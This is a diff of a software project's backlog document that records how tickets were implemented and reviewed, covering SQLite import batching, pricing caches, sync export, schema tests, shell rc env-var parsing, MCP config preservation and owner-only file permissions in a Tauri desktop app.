 **Problem.** For every assistant message, insert_session_log_entry (services/session_usage.rs:554-671): takes the global DB mutex (`let conn = lock_conn!(db.conn);` :559); runs find_existing_row (:588) and has_matching_proxy_usage_log (:593); resolves pricing through an uncached find_model_pricing candidate walk (up to ~10 exact + prefix queries for an unpriced model); executes an autocommit INSERT (no WAL / journal PRAGMA is configured anywhere, so each row is its own fsync'd rollback-journal commit); and calls crate::usage_events::notify_log_recorded() per inserted row (:621, :666). The cursor is then written separately by update_sync_state (:408) under another lock (:541). Codex does the same per event (insert_codex_session_entry :597-710, lock at :605, should_skip_session_insert at :629). A first sync of a large ~/.claude/projects or ~/.codex/sessions tree (tens of thousands of messages) therefore performs tens of thousands of single-row commits while repeatedly taking the mutex the proxy and UI also need. Worse, insert errors are only warned and counted as skipped (session_usage.rs:400-403; codex :577-582) while the cursor still advances past them (:407-408; codex :588-590), so a transient SQLite error (busy, disk full, I/O) permanently loses those messages.
@@ -997,12 +1288,17 @@ Note: Codex cannot over-report imports today (should_skip_session_insert checks 
 
 **Review notes.** Both lenses verified the per-message lock + autocommit INSERT + uncached pricing + per-row notify and, more importantly, that insert errors are counted as skipped while the cursor still advances (session_usage.rs:400-408, codex :577-590), losing messages on transient errors. Both refuted the Codex over-report claim. Took the design lens's lighter design (per-row fns take &Connection, a chunked write_rows_in_chunks helper, cursor upsert in the last chunk's transaction, commit_hook-based tests; rusqlite 'hooks' feature is enabled, Cargo.toml:73) over a new writer module; kept the evidence lens's porting note and the changes()-based count criterion.
 
+**Implementation outcome.** done (review approved) — batch C13; commits 56e8594.
+
+- Implementer: The Claude and Codex importers now gather a file's rows first, then write them through write_rows_in_chunks. Each chunk is at most 500 rows in one locked transaction, the cursor is written in the last chunk's transaction, and an error rolls back that chunk and is returned so the cursor does not advance. The per-row functions take &Connection plus a per-file PricingCache. Import counts come from changes() or update_session_snapshot, the UI is notified once per file, and session_created_at is shared. Small deviations: Claude messages are kept in file order (Vec plus index instead of HashMap) so chunk boundaries are predictable, and Codex rows are a CodexUsageRow struct instead of a tuple.
+- Reviewer: No defects found. Checked the following. (1) write_rows_in_chunks and write_chunk lock the connection once per chunk of at most 500 rows inside unchecked_transaction. The cursor upsert runs inside the last chunk's transaction. On an Err from the write closure, the cursor upsert or the commit, the rusqlite Transaction drop rolls back the chunk, including after RAISE(ABORT). Earlier chunks stay committed and are deduplicated by request_id or snapshot-supersede on retry. With no rows, only the cursor is written, in a single commit. (2) No lock is re-entered: the closures use only the passed &Connection, and get_sync_state and get_codex_sync_state release the lock before writing. (3) Pricing cache keys match the spec: the raw model for Claude, normalize_codex_model for Codex. A miss is cached as None. (4) Import counts come from INSERT changes() or update_session_snapshot. notify_log_recorded runs once per file, including after a partial failure. (5) session_created_at is shared by all importers. (6) Messages are kept in file order and the replace rule is unchanged. All acceptance tests exist and test the behaviour, not their own setup: commit_hook counts are 3 for 1200 rows and 1 for 10 rows, the trigger-failure test checks the cursor is unchanged and there are no duplicates after retry, the cfg(test) miss counter shows 1 database lookup for 50 rows, and re-syncing after a cursor reset writes 0 rows with no notification. The ported per-row tests keep their assertions.
+
 #### DB2-09
 
 **Make usage-cost backfill cheap: cache pricing misses, resolve distinct keys first and skip no-op updates**
 
 - Type: perf · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C12 (L4_usage) · Status: planned
+- Batch: C12 (L4_usage) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/usage_stats.rs`
 
 **Problem.** backfill_missing_usage_costs_on_conn (usage_stats.rs:1824-1879) loads every zero-cost row that has usage into a Vec (`rows.collect::<Result<Vec<_>, _>>()?` :1844) and calls maybe_backfill_log_costs for each. get_model_pricing_cached does not cache misses (`let Some(..) = row else { return Ok(None); };` :1979-1982), so every row of an unpriced model repeats the full candidate walk in find_model_pricing_row (:2050-2075): up to ~10 exact lookups plus `LIKE ?` prefix queries, which SQLite cannot serve from the model_id PK (default case-insensitive LIKE), i.e. a scan of ~180 pricing rows each. maybe_backfill_log_costs also issues the UPDATE when the computed total is 0 (a model priced at 0, or a 0 multiplier) (:1942-1962); such a row stays in the `CAST(total_cost_usd AS REAL) <= 0` set and is rewritten on every pass. The full backfill runs inside the DB mutex at startup (lib.rs:1186-1191) and before each prune that has rows to delete (dao/usage_rollup.rs:84, roughly daily, including on the setup thread via Database::init until DB2-07 removes that), and the miss problem also hits get_request_logs (:1652) and get_request_detail (:1689) per displayed row. A user with a long history of an unpriced custom model (the FTR2-12 scenario) pays O(rows x candidates) queries on each startup while proxy logging and the UI wait on the mutex.
@@ -1026,12 +1322,17 @@ Note: Codex cannot over-report imports today (should_skip_session_insert checks 
 
 **Review notes.** Both lenses verified uncached misses (usage_stats.rs:1979-1982), whole-set row loading and UPDATEs of zero-total rows. They disagreed on step 4 (drop the prune from Database::init): moved it to DB2-07, which needs the startup-order change for correctness, and carried the evidence lens's corrections there (keep init's incremental_vacuum; on-disk test). Took the design lens's correction that the pre-prune backfill runs only when rows cross the cutoff (~daily) and its simpler DISTINCT-key pre-pass. compute_log_costs is made pub(crate) for DB2-12.
 
+**Implementation outcome.** done (review added fixes) — batch C12; commits adad169; review fixes e5cb7cc.
+
+- Implementer: Pricing caches are now HashMap<String, Option<PricingInfo>> (misses cached, cfg(test) thread-local miss counter). get_log_model_pricing_cached became resolve_log_pricing(pricing_model, model, request_model) with the same rules; the backfill resolves each scope-filtered DISTINCT key once and returns early when nothing resolves. The cost math is now pub(crate) compute_log_costs (PricingInfo and ComputedCosts are pub(crate) for DB2-12), and rows whose computed total is 0 are not UPDATEd; Database::init and the prune were not touched.
+- Reviewer: The resolution rules match the old get_log_model_pricing_cached; the existing tests plus the new resolve_log_pricing_matches_existing_rules confirm this. The DISTINCT keys and the retain tuple compare raw column values the same way, so no rows are dropped by mistake. Misses are cached, with a cfg(test) thread-local counter. Rows with a computed total of 0 are not UPDATEd, and Database::init and the prune were not touched. The tests check real behavior: an unreadable-row trick shows that no rows are loaded, and total_changes deltas show that nothing is written. One gap in the perf goal, fixed: a key whose resolved price is 0 for every component (e.g. ':free' models) still counted as resolvable. Every startup or pre-prune backfill therefore loaded all zero-cost rows of that model's history even though none could ever be written. Keys like that are now treated as non-resolvable (PricingInfo::is_free). The new test backfill_does_not_load_rows_of_free_models covers it. Accepted per spec: when the multiplier is 0, the per-component costs are no longer stored on backfill (the total was always 0). Display recomputes them, and nothing aggregates the component columns.
+
 #### DB2-16
 
 **Dump the sync export straight from the live connection instead of copying the whole database into memory**
 
 - Type: perf · Priority: P2 · Effort: S · Review value 3/5, confidence 5/5 (evidence lens: accept, design lens: revise)
-- Batch: C11 (L4_usage) · Status: planned
+- Batch: C11 (L4_usage) · Status: done (review approved)
 - Files: `src-tauri/src/database/backup.rs`
 
 **Problem.** export_sql_string_for_sync (database/backup.rs:123-126) calls `let snapshot = self.snapshot_to_memory()?;`. snapshot_to_memory (:221-235) holds the global connection lock while `Backup::new(&conn, &mut snapshot)` and `backup.step(-1)` copy every page of the database into an in-memory connection. dump_sql then skips the data of SYNC_SKIP_TABLES (:86-93), which are exactly the large tables: proxy_request_logs, stream_check_logs, provider_health, proxy_live_backup, usage_daily_rollups and session_log_sync. Every WebDAV or S3 upload therefore allocates a RAM copy of the whole database, often hundreds of MB with 30 to 365 days of request logs, just to serialize a few hundred KB of config tables. During the copy the proxy and UI are blocked on the mutex. The callers are build_local_snapshot (services/sync_protocol.rs:125-130) and webdav_sync/archive.rs:648, both triggered by auto-sync after config edits. The full export (export_sql_string :117-120) legitimately needs every table, and keeps the snapshot.
@@ -1049,12 +1350,17 @@ Note: Codex cannot over-report imports today (should_skip_session_insert checks 
 
 **Review notes.** Both lenses verified the sync export copies every page into RAM under the global mutex only to skip the data of exactly the large tables, and that dump_sql (backup.rs:563-649) is read-only (I re-checked: it only reads PRAGMA user_version and emits PRAGMA text). Took the design lens's correction: no BEGIN/COMMIT on the shared live connection (the mutex already excludes writers, and an error between BEGIN and COMMIT would leave the connection inside an open transaction), no debug_assert; a doc comment keeps dump_sql read-only. Clear, small, low-risk win.
 
+**Implementation outcome.** done (review approved) — batch C11; commits 852b491.
+
+- Implementer: export_sql_string_for_sync now dumps from the live connection under lock_conn!, with no snapshot and no BEGIN/COMMIT; the full export keeps its snapshot, and dump_sql's doc comment now says it must stay read-only. The snapshot counter is a cfg(test) thread_local Cell instead of the AtomicUsize the spec asked for, so tests running in parallel cannot disturb each other's counts. Tests added: sync_export_matches_snapshot_export (10,000 logs) and sync_export_does_not_snapshot.
+- Reviewer: No defects. export_sql_string_for_sync now dumps from the live connection under lock_conn!, with no snapshot and no BEGIN/COMMIT. dump_sql is read-only (it runs a PRAGMA user_version read, sqlite_master reads and SELECTs), and its doc comment now says it must stay that way. The full export keeps its snapshot. The snapshot counter is a cfg(test) thread_local Cell rather than the AtomicUsize in the spec; this is an acceptable deviation that keeps parallel tests isolated. sync_export_matches_snapshot_export (10,000 logs plus MCP, prompts and settings) and sync_export_does_not_snapshot both assert the acceptance criteria and pass. Callers (sync_protocol::build_local_snapshot, webdav archive) are unchanged.
+
 #### DB2-01
 
 **Add characterization tests for the usage query layer: filter matrix, pagination and cross-query invariants**
 
 - Type: test · Priority: P2 · Effort: M · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: revise)
-- Batch: C11 (L4_usage) · Status: planned
+- Batch: C11 (L4_usage) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/usage_stats_query_tests.rs (new)`, `src-tauri/src/services/usage_stats.rs (adds one #[cfg(test)] mod line only)`
 
 **Problem.** services/usage_stats.rs is 4581 lines. Six query functions each build their own SQL and positional params: get_usage_summary (usage_stats.rs:693-851), get_usage_summary_by_app (:854-1014), get_daily_trends (:1017-1271), get_provider_stats (:1274-1415), get_model_stats (:1418-1562) and get_request_logs (:1565-1662). Parameter order is fragile: get_usage_summary concatenates detail then rollup params (comment "detail params first, then rollup params" near :801), the hourly branch of get_daily_trends mixes numbered ?1..?3 with trailing unnumbered `?` (:1072-1104), and get_request_logs pushes LIMIT/OFFSET after the filter params (:1621-1623). The existing tests (mod tests from :2371) each pin one scenario: test_provider_and_model_filters_cover_detail_and_rollup (:3290), the partial-day rollup exclusions (:3209, :3980, :4301) and test_hourly_trend_totals_match_summary (:4235). Nothing checks that the six functions agree with each other across the app x provider x model x range matrix, and several paths have no coverage: pagination (`let offset = page * page_size;` :1621), the status_code filter (:1592-1595), the inclusive end bound (`l.created_at <= ?` :1600-1603), get_request_detail (:1665-1696) and the empty rollup-bounds branch (`conditions.push("1 = 0")`, push_rollup_date_filters :656-676). DB2-02 and DB2-03 rewrite these WHERE builders; without a characterization net a parameter-order slip would silently produce wrong dashboard totals.
@@ -1090,12 +1396,17 @@ Notes for the implementer:
 
 **Review notes.** Both lenses verified the six query fns and the untested paths (pagination, status filter, inclusive end, get_request_detail, '1 = 0' rollup branch). Took the design lens's proposal (local helpers because tests::* helpers are private; non-zero costs so get_request_logs' backfill cannot mutate rows mid-test; explicit-range-only invariants; by_app semantics) plus the evidence lens's implementer notes (provider total_tokens semantics, hourly-trend/rollup gap). Fixed a factual slip in the design text: input_token_semantics=0 is LEGACY (subtracts cache reads for codex/gemini), so fixtures must use FRESH (2).
 
+**Implementation outcome.** done (review added fixes) — batch C11; commits 8ca77fa, 0da141a; review fixes 756c2e2.
+
+- Implementer: New src-tauri/src/services/usage_stats_query_tests.rs; the only production change is the #[cfg(test)] #[path] mod line at the end of usage_stats.rs. It covers a 60-row and 9-rollup fixture against an oracle over a 90-cell matrix (summary, provider and model per-group stats, trends, by_app), plus request-log pagination, status filter, inclusive bounds and the `1 = 0` empty-bounds branch. Two bugs found at HEAD are pinned with // KNOWN: and not fixed: get_request_detail always fails with 'ambiguous column name: created_at', and the hourly trend branch ignores rollups for a sub-24 h window that covers a whole rolled-up day.
+- Reviewer: All acceptance criteria are met. The only production change is the #[cfg(test)] #[path] mod line. The suite covers 90 cells across 5 aggregate functions (summary, provider, model, trends, by_app) plus the request-log pagination, status, bounds and detail tests, and runs in about 0.35 s. Every cost is non-zero with at most 4 decimals, which the fixture asserts. Both KNOWN pins are real bugs at HEAD: get_request_detail fails with 'ambiguous column name: created_at' because a bare created_at sits next to LEFT JOIN providers, and the hourly trend branch ignores rollups. My own mutations were caught: unfolding the app filter in the hourly trend branch and in get_provider_stats' rollup side. Defect fixed: known_hourly_trend_skips_rollups_of_a_fully_covered_day always used local day 41, so the test depended on the calendar date. When day 41 is a DST fall-back day it is 25 h long, the window takes the daily branch, and the test failed with 12 != 1. A midnight spring-forward gap on day 41 empties the rollup bounds, and the test failed with 1 != 12. Both failures were reproduced with POSIX TZ rules placing the transition on day 41 or day 40. The fix picks the first of day 41 / day 40 that is a regular local day (at most 24 h, rollup bounds exactly that day), each with its own explicit expected counts. Rerun after the fix with TZ unset, UTC and a set of DST and midnight-transition zones, including Europe/Berlin, America/Los_Angeles, America/Havana, America/Santiago, Asia/Beirut, Africa/Cairo and Antarctica/Troll: all pass. One remaining failure only appears with exotic POSIX J-rule TZ strings while 'today' is in DST. That comes from chrono itself: from_local_datetime disagrees with glibc and with timestamp_opt. It does not happen with tzfile zones and is not fixed.
+
 #### DB2-15
 
 **Add a schema-equivalence test proving a database migrated from v1 matches a freshly created one**
 
 - Type: test · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: accept, design lens: accept)
-- Batch: C11 (L4_usage) · Status: planned
+- Batch: C11 (L4_usage) · Status: done (review approved)
 - Files: `src-tauri/src/database/schema_equivalence_tests.rs (new)`, `src-tauri/src/database/mod.rs (one #[cfg(test)] mod line)`, `src-tauri/src/database/tests.rs (make V3_8_SCHEMA_V1_SQL / LEGACY_SCHEMA_SQL pub(super))`
 
 **Problem.** Upgrades depend on two code paths staying in sync. create_tables_on_conn defines the current DDL (schema.rs:26-311, plus the index helpers at :2801-2847). The migration chain v0 to v15 (apply_schema_migrations_on_conn :416-534, with migrate_* steps from :536 to :1512) evolves old databases with ALTERs. The tests check individual steps only:
@@ -1122,6 +1433,11 @@ Nothing checks that a fully migrated database ends with the same columns (type, 
 
 **Review notes.** Both lenses accepted: create_tables_on_conn and the v0..v15 migration chain are separate code paths and existing tests only check individual steps. Merged the design lens's notes (column set comparison, dflt_value normalization, LEGACY_SCHEMA_SQL as a second source) and the visibility facts (V3_8_SCHEMA_V1_SQL is a private const in the private tests module -> pub(super); ensure_model_pricing_seeded_on_conn is pub(super) and reachable from a database child module). Small test-only ticket that guards DB2-03/DB2-04/DB2-06.
 
+**Implementation outcome.** done (review approved) — batch C11; commits 2052226.
+
+- Implementer: New src-tauri/src/database/schema_equivalence_tests.rs, wired with a plain `#[cfg(test)] mod schema_equivalence_tests;` in database/mod.rs (no #[path] needed in a mod.rs); V3_8_SCHEMA_V1_SQL and LEGACY_SCHEMA_SQL are now pub(super). The v1-migrated schema matches a fresh one exactly; the synthetic v0 fixture shows 3 differences (providers.website_url, mcp_servers.enabled_claude and the provider_endpoints FK are missing from the fixture), which are allowlisted in KNOWN_DRIFT with reasons. Stale allowlist entries fail, the startup sequence is idempotent, and a temporary CREATE-only column (not committed) gave the readable diff 'table `providers`, column `drift_probe`: missing after migration'.
+- Reviewer: No defects. The fingerprint compares the column set (type, not null, normalized default, pk), indexes (unique, origin, partial, xinfo columns, normalized definition), foreign keys and views/triggers. The v1-migrated schema matches a fresh one exactly. The 3 v0 KNOWN_DRIFT entries come from gaps in the synthetic LEGACY_SCHEMA_SQL fixture, each with a written reason, and stale entries fail. The startup sequence is checked for idempotence, and user_version == SCHEMA_VERSION is asserted. I checked the failure path by temporarily adding drift_probe and changing the meta default in create_tables_on_conn (reverted). The output was the readable lines 'table `providers`, column `drift_probe`: missing after migration' and 'table `providers`, column `meta`, field `default`: fresh=Some("[]") migrated=Some("{}")' for both v0 and v1.
+
 ### CFG — Client config writers, MCP & prompts
 
 #### CFG2-09
@@ -1129,7 +1445,7 @@ Nothing checks that a fully migrated database ends with the same columns (type, 
 **Env-conflict cleanup: parse each assignment word correctly so deleting one variable never deletes another variable or a command on the same line**
 
 - Type: fix · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
-- Batch: C19 (L5_cfg) · Status: planned
+- Batch: C19 (L5_cfg) · Status: done (review added fixes)
 - Files: `src-tauri/src/services/env_checker.rs`, `src-tauri/src/services/env_manager.rs`
 
 **Problem.** env_checker.rs:131-150 parse_assignment returns (name, rest_of_line): `let value = after_name.strip_prefix('=')?; Some((name, value))`. Three line shapes go wrong:
@@ -1162,12 +1478,17 @@ scan_rc_content reports one EnvConflict per matching assignment with the unquote
 
 **Review notes.** Both lenses revise identically in substance (drop declare/typeset scope creep). Took the design lens's precise grammar, span-based removal and needs_manual_edit cases; corrected the evidence lens's 'table test passes unchanged' (parse_assignment's return type changes, so the test is ported with identical outcomes). Real data loss: a known phase-1 follow-up.
 
+**Implementation outcome.** done (review added fixes) — batch C19; commits 7ad97cf; review fixes 40f9060.
+
+- Implementer: env_checker now has one shell tokenizer (moved from env_manager's scan_shell_line). It feeds parse_assignments, which returns an AssignmentLine with unquoted values, word spans, exports_names and manual_edit (MultiLine/OtherCommand), plus a per-assignment needs_manual_edit flag for values containing $(...), backticks, $'...' or a glued redirection. env_manager groups removals by (file, line), and remove_assignments either removes the whole line as before or cuts only the requested words. Deviations: the return type is Option<AssignmentLine> rather than Option<Vec<Assignment>>; the old "重复指定" (duplicate line) rejection is now a stale-line error; the $( cases that the parseable test used to delete are now refused under a new "请手动编辑该文件" (edit manually) message.
+- Reviewer: The word-level parser is correct. I probed it with about 50 extra edge cases (bare export names, glued and standalone redirections, here-strings, background `&`, tabs, nested `${..".."..}`, `$'..'`, escaped `#`, `A=1 >x B=2 cmd`) and none of them led to deleting the wrong word or a different command. Every acceptance criterion is met and the old test table was ported with the same accept/reject outcomes. One defect came from the new multi-assignment reporting: `export A=1 A=2` produced two conflicts with the same name and source line. The banner keys its rows and selection by `name:sourcePath`, so this gave duplicate React keys and a select-all checkbox that could never be checked, and the backup stored both values. Fixed: scan_rc_content now reports each name once per line, with the last value (the one the shell keeps). Tests were extended for this in scan_rc_content and in remove_assignments (`export A=1 B=2 A=3` minus A gives `export B=2`). Known limitation left as is, because the ticket explicitly does not cover it and an existing test requires `${B:-x}` lines to stay deletable: values using `$VAR`, `${..}` or a leading `~` are restored as single-quoted literals, so Undo/restore writes back a different value for them (the restore behaviour is unchanged by this batch).
+
 #### CFG2-R1
 
 **Keep the live [mcp_servers] table when a provider switch or takeover rewrites Codex/Grok config.toml, so user-added servers and live-only keys are not deleted**
 
 - Type: fix · Priority: P1 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: accept, design lens: accept)
-- Batch: C17 (L5_cfg) · Status: planned
+- Batch: C17 (L5_cfg) · Status: done (review added fixes)
 - Files: `src-tauri/src/codex_config.rs`, `src-tauri/src/grok_config.rs`, `src-tauri/tests/provider_service.rs`
 
 **Problem.** For Codex and Grok Build, MCP servers live in the same config.toml as the provider settings, and every provider switch replaces that file wholesale, then re-projects MCP servers from the DB: services/provider/mod.rs:90 `// 重写 live 会整体替换 config.toml（有意设计），[mcp_servers] 随之丢失，写完必须立刻从 DB 重新投影启用的 MCP`. The final writers are codex_config.rs:211 write_codex_live_atomic and :308 write_codex_live_config_atomic (`write_text_file(&config_path, &cfg_text)`), reached from write_live_with_common_config (services/provider/live.rs:698-718) and write_codex_live_for_provider (:1700) for switches, saves that rewrite live, official-provider reapply, universal sync and proxy takeover (services/proxy.rs:2954/3018/3073). Grok does the same through grok_config.rs:345 write_grok_live_settings (`write_text_file(&get_grok_config_path(), config)`). The stored provider config never contains [mcp_servers]: the backfill strips it (services/provider/live.rs:867-869 strip_codex_mcp_servers_from_settings, codex_config.rs:1653-1680, grok_config.rs:272), and common-config extraction drops it too.
@@ -1190,13 +1511,18 @@ Consequence: any [mcp_servers.X] that is not in cc-switch's DB is silently and p
 
 **Review notes.** Both lenses independently filed CFG2-R1 for the same data loss, with different fixes. Verified at HEAD: codex_config.rs:308-320 / grok_config.rs:345-357 replace the whole file, provider/mod.rs:90 documents the wipe, and lib.rs:843 imports only when the MCP table is empty. Chose the design lens's writer-level carry-over (covers takeover writers too, no DB side effects, also preserves live-only keys) and folded in the evidence lens's problem detail. Dropped the CFG2-02 dependency: this is the P1 fix, and CFG2-02 now depends on it.
 
+**Implementation outcome.** done (review added fixes) — batch C17; commits 766e7d2; review fixes 0b28147.
+
+- Implementer: Added pub(crate) codex_config::carry_over_live_mcp_servers. When the new text has no top-level mcp_servers, it clones the live item with its formatting and appends it after the new text's tables (table positions are shifted). It is called in write_codex_live_atomic, write_codex_live_config_atomic and grok_config::write_grok_live_settings; the legacy [mcp.servers] form is not carried. Tests: 6 codex_config unit tests, 1 grok_config unit test, and Codex and Grok switch integration tests in tests/provider_service.rs (unmanaged server kept byte-identical, DB-enabled server projected, server disabled for the app removed). One assertion in switch_codex_syncs_shared_keys_from_live_into_common_config was updated: it expected the live [mcp_servers.echo], which is not in the DB, to be wiped, and it is now carried over.
+- Reviewer: The carry_over_live_mcp_servers helper and its calls in write_codex_live_atomic, write_codex_live_config_atomic and write_grok_live_settings are correct. Table positions are shifted after the new document's tables, and the item is written as given when the new text defines mcp_servers. Missing or unparsable live files are skipped and the legacy [mcp.servers] form is not carried. The MCP projection (sync_single_server_to_codex / remove_server_from_codex, run per server) keeps unmanaged entries. The integration tests cover the acceptance criteria, and the updated switch_codex_syncs_shared_keys_from_live_into_common_config assertion matches the new contract. One gap remained: ProxyService::write_codex_live_verbatim wrote config.toml directly with write_text_file in two branches, so carry-over did not run there. Those branches are a snapshot with empty auth {} (a takeover to the built-in codex-official seed) and a snapshot with no auth (config-only backup). A takeover or restore through these branches with a snapshot that has no [mcp_servers] still wiped servers added outside CC Switch. Fixed: both branches now go through carry_over_live_mcp_servers, and a new proxy unit test covers both. I confirmed the test fails without the fix. Smaller additions: carry_over now logs a warning when the live file exists but cannot be read (it was silently skipped), and a new unit test covers dotted and inline live mcp_servers forms with a new text that has no trailing newline (output stays valid TOML and only mcp_servers is carried). Known limitation, as the implementer noted and the spec allows: live-only keys inside DB-managed entries are still replaced when the projection rewrites that entry.
+
 #### CFG2-01
 
 **Claude/Gemini MCP projection: edit mcpServers in place (keep order and unmanaged entries), skip no-op writes, read Gemini settings.json leniently, drop the legacy whole-map sync**
 
 - Type: fix · Priority: P2 · Effort: M · Review value 4/5, confidence 4/5 (evidence lens: revise, design lens: revise)
 - Reissued from phase-1 backlog ticket CFG-05
-- Batch: C18 (L5_cfg) · Status: planned
+- Batch: C18 (L5_cfg) · Status: done (review approved)
 - Files: `src-tauri/src/claude_mcp.rs`, `src-tauri/src/gemini_mcp.rs`, `src-tauri/src/gemini_config.rs`, `src-tauri/src/mcp/claude.rs`, `src-tauri/src/mcp/gemini.rs`, `src-tauri/src/mcp/mod.rs`, `src-tauri/src/lib.rs`, `src-tauri/tests/import_export_sync.rs`, `src-tauri/tests/mcp_commands.rs`
 
 **Problem.** Verified at HEAD e59481a.
@@ -1234,12 +1560,17 @@ Leave the Claude import parse-error text unchanged: tests/mcp_commands.rs:605 as
 
 **Review notes.** Both lenses revise. Took the design lens's in-place apply_mcp_server_changes API (also fixes per-server rewrites of ~/.claude.json and rewriting unmanaged entries) plus the evidence lens's facts: shift_remove also for the inner helper-field strip, mcp_commands.rs:605 line, inode-based no-op assertions in integration tests. Verified at HEAD: HashMap API, unconditional writes, whole-map reconversion, legacy helpers only used by one test.
 
+**Implementation outcome.** done (review approved) — batch C18; commits a5103f1.
+
+- Implementer: claude_mcp.rs and gemini_mcp.rs now expose apply_mcp_server_changes(upserts, removals) -> bool. It edits mcpServers in place: positions are kept, new ids are appended, removals use shift_remove, unmanaged entries are not touched, nothing is written when the parsed value is unchanged, and ~/.claude.json is re-read before writing (up to 3 attempts, covered by a cfg(test) hook test). Gemini reads leniently through the new gemini_config::parse_gemini_settings_lenient and backs up only when it really rewrites a JSON5 file. The legacy sync_enabled_to_claude/gemini and collect_enabled_servers are deleted and the import_export_sync test is ported. Small extra fix in the same bug class: clear_has_completed_onboarding now uses shift_remove.
+- Reviewer: No defects found. Checked every acceptance criterion against the code and its tests. Positions are kept and new ids are appended. Removals and the inner helper-field strip use shift_remove. Unmanaged entries are never converted. The no-op check compares Values (IndexMap equality ignores order), so a re-sync with the same content does not write even when the inner key order differs. A removal with no file does not create it. Before writing, ~/.claude.json is re-read and the change is retried up to 3 times; a cfg(test) thread-local hook tests both the merge and the give-up path. Gemini reads JSON5 leniently and backs up only on a real JSON5 rewrite, never on import or a no-op. The root-not-object error stays invalid_gemini_settings. parse_gemini_settings behaves as before. The legacy sync_enabled_to_claude/gemini and collect_enabled_servers are gone. The import_export_sync test is ported, and the mcp_commands integration test checks order and no-op writes by bytes and inode. The Claude import parse-error text is unchanged.
+
 #### CFG2-11
 
 **Security: create new config files owner-only (0600) so credential-bearing files are never world-readable**
 
 - Type: fix · Priority: P1 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: revise, design lens: accept)
-- Batch: C19 (L5_cfg) · Status: planned
+- Batch: C19 (L5_cfg) · Status: done (review approved)
 - Files: `src-tauri/src/config.rs`
 
 **Problem.** config.rs:300-304 documents and implements `unix 下保留目标文件原有权限；新文件沿用 umask 决定的默认权限` for atomic_write. final_file_mode (363-380) returns `fs::metadata(dest).ok().map(...)`, which is None for a new file, so create_temp_file (config.rs:435) falls back to 0o666 & umask, typically 0644. Only a few writers opt into atomic_write_private (codex auth.json, gemini .env, settings.json, db backups). Many files that carry API keys are written with the non-private writers and are therefore created world-readable on a shared or multi-user machine:
@@ -1271,12 +1602,17 @@ The existing test config.rs:816 atomic_write_new_file_uses_umask_default_mode lo
 
 **Review notes.** Both lenses agree on the global new-file default and on the correction that the SQL export was already fixed by A9-06 (import_export.rs:108 is the CSV export). Merged the design lens's caller list (adds Claude Desktop profiles) and symlink test with the evidence lens's doc-comment/CSV criterion.
 
+**Implementation outcome.** done (review approved) — batch C19; commits f37abec.
+
+- Implementer: On unix, final_file_mode returns 0600 when the destination does not exist (including the target of a dangling symlink), and existing files keep their mode. Doc comments are updated, the umask test is replaced by atomic_write_new_file_is_owner_only (also covers write_json_file and write_text_file), the mode, symlink and dangling-symlink tests now check the resulting modes, and the CSV export test checks 0600. The optional provider_service integration assertion was not added.
+- Reviewer: None found. final_file_mode returns 0600 for a missing destination, including the target of a dangling symlink, and existing files keep their mode. The symlink fallback path is still correct, atomic_write_private is unchanged, and the non-unix branch is unchanged. Doc comments are updated. Tests cover new files via atomic_write, write_json_file and write_text_file, existing modes 0644/0640/0600, symlink and dangling-symlink targets, and the CSV export at 0600. I checked every atomic_write/write_text_file/write_json_file caller: all write per-user config or user-chosen export paths. The executable scripts in misc.rs use fs::write plus an explicit chmod, so they are not affected. The optional provider_service integration assertion was not added; the ticket marks it optional.
+
 #### CFG2-R2
 
 **Let users undo an env-conflict deletion: add a Restore action to the delete toast (wire the unused restore_env_backup command)**
 
 - Type: feature · Priority: P2 · Effort: S · Review value 3/5, confidence 4/5 (evidence lens: not reviewed (new ticket from design lens; evidence check done by reconciler), design lens: accept)
-- Batch: C19 (L5_cfg) · Status: planned
+- Batch: C19 (L5_cfg) · Status: done (review approved)
 - Files: `src/components/env/EnvWarningBanner.tsx`, `src/App.tsx`, `src/i18n/locales/en.json`, `src/i18n/locales/zh.json`, `src/i18n/locales/zh-TW.json`, `src/i18n/locales/ja.json`, `tests/msw/handlers.ts`, `tests/components/EnvWarningBanner.test.tsx`
 
 **Problem.** Deleting env conflicts edits the user's shell rc files. The confirm dialog promises recovery (en.json:2230 env.confirm.backupNotice: "A backup will be created automatically before deletion. You can restore it later."), and the backend has the restore path: commands/env.rs:20 restore_env_backup (registered at lib.rs:1408) -> services/env_manager.rs restore_from_backup / restore_conflicts, which re-appends `export NAME='value'` lines after validating the target rc file. src/lib/api/env.ts:34 restoreEnvBackup wraps it, but nothing in src calls restoreEnvBackup (grep). EnvWarningBanner.handleDelete (EnvWarningBanner.tsx:61-95) only shows the backup path in a 5 s toast. After a mistaken deletion the user has to find ~/.cc-switch/backups/env-backup-*.json and re-type API keys by hand.
@@ -1297,12 +1633,17 @@ The existing test config.rs:816 atomic_write_new_file_uses_umask_default_mode lo
 
 **Review notes.** New ticket from the design lens. I did the evidence check: restoreEnvBackup (src/lib/api/env.ts:34) has no caller in src, restore_env_backup is registered (lib.rs:1408), and the banner's success toast (EnvWarningBanner.tsx:77-83) has no action. tests/msw/handlers.ts has no delete_env_vars/restore_env_backup handlers yet. Small frontend-only feature that makes a destructive action undoable.
 
+**Implementation outcome.** done (review approved) — batch C19; commits a856972.
+
+- Implementer: The delete toast now lasts 10 s and has an Undo action. The restore handler uses no component state; it calls restoreEnvBackup, shows a success or error toast and calls the new onRestored prop. App.tsx has a refreshEnvConflicts helper used by both onDeleted and onRestored, env.restore.* keys are added in all 4 locales, the MSW handlers and tests/components/EnvWarningBanner.test.tsx are new, and the confirm dialog description now renders as a div (asChild) to fix a pre-existing nested <p> warning.
+- Reviewer: None found. The toast has the Undo action and a 10 s duration. handleRestore uses no component state, and the test unmounts the banner before clicking the action, which shows it still works. The error path shows the localized title with the backend message. App.tsx has a refreshEnvConflicts helper used by both onDeleted and onRestored. The env.restore.* keys exist in all 4 locales with the specified translations. The MSW defaults for delete_env_vars and restore_env_backup are added. Changing DialogDescription to asChild fixes a real nested-<p> warning the new test would otherwise hit, so it is justified.
+
 #### CFG2-15
 
 **MCP projection round-trip test matrix across all six apps with a documented per-app normalization table**
 
